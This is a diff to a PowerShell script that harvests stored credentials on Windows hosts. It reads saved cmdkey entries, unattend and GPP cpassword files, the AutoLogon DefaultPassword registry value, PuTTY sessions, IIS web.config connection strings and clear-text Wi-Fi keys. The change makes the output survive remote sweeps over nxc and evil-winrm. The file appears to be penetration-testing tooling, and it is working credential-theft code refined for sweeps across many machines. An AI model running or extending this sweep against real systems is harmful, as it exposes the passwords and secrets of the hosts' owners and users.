@@ -5,7 +5,12 @@
 [CmdletBinding()]
 param()
 
-function Section($t) { Write-Host "`n=== $t ===" -ForegroundColor Cyan }
+# F-W-01: emit to the output stream, not the host stream. Write-Host writes
+# to the Information stream, which is silently dropped by nxc / evil-winrm
+# and most WinRM-based sweep transports, so credentialed remote sweeps saw
+# zero rows regardless of findings. Implicit emission survives both local
+# interactive use (shown in the console) and remoting.
+function Section($t) { ""; "=== $t ===" }
 
 Section "cmdkey /list (saved RDP/network creds)"
 cmdkey /list
@@ -38,7 +43,7 @@ $paths = @(
 )
 foreach ($p in $paths) {
     if (Test-Path $p) {
-        Write-Host "[+] $p" -ForegroundColor Green
+        "[+] $p"
         Select-String -Path $p -Pattern 'Password|UserAccount|AutoLogon' -ErrorAction SilentlyContinue
     }
 }
@@ -50,7 +55,7 @@ foreach ($p in $gppPaths) {
         Get-ChildItem $p -Recurse -ErrorAction SilentlyContinue `
             -Include 'Groups.xml','Services.xml','Scheduledtasks.xml','DataSources.xml','Printers.xml','Drives.xml' |
             ForEach-Object {
-                Write-Host "[+] $($_.FullName)" -ForegroundColor Green
+                "[+] $($_.FullName)"
                 Select-String -Path $_.FullName -Pattern 'cpassword' -ErrorAction SilentlyContinue
             }
     }
@@ -59,9 +64,9 @@ foreach ($p in $gppPaths) {
 Section "AutoLogon registry"
 $al = Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon' -ErrorAction SilentlyContinue
 if ($al) {
-    if ($al.DefaultUserName) { Write-Host "DefaultUserName : $($al.DefaultUserName)" -ForegroundColor Yellow }
-    if ($al.DefaultPassword) { Write-Host "DefaultPassword : $($al.DefaultPassword)" -ForegroundColor Green }
-    if ($al.DefaultDomain)   { Write-Host "DefaultDomain   : $($al.DefaultDomain)" }
+    if ($al.DefaultUserName) { "DefaultUserName : $($al.DefaultUserName)" }
+    if ($al.DefaultPassword) { "DefaultPassword : $($al.DefaultPassword)" }
+    if ($al.DefaultDomain)   { "DefaultDomain   : $($al.DefaultDomain)" }
 }
 
 Section "PuTTY saved sessions"
@@ -80,7 +85,7 @@ Section "IIS web.config files"
 Get-ChildItem 'C:\inetpub' -Recurse -Filter web.config -ErrorAction SilentlyContinue |
     Select-Object -First 50 FullName |
     ForEach-Object {
-        Write-Host "[+] $($_.FullName)" -ForegroundColor Green
+        "[+] $($_.FullName)"
         Select-String -Path $_.FullName -Pattern 'connectionString|password=' -ErrorAction SilentlyContinue |
             Select-Object -First 5
     }
@@ -98,6 +103,6 @@ foreach ($line in $profiles) {
     if ($name) {
         $details = netsh wlan show profile name="$name" key=clear
         $pw = $details | Select-String 'Key Content'
-        if ($pw) { Write-Host "[+] $name : $pw" -ForegroundColor Green }
+        if ($pw) { "[+] $name : $pw" }
     }
 }
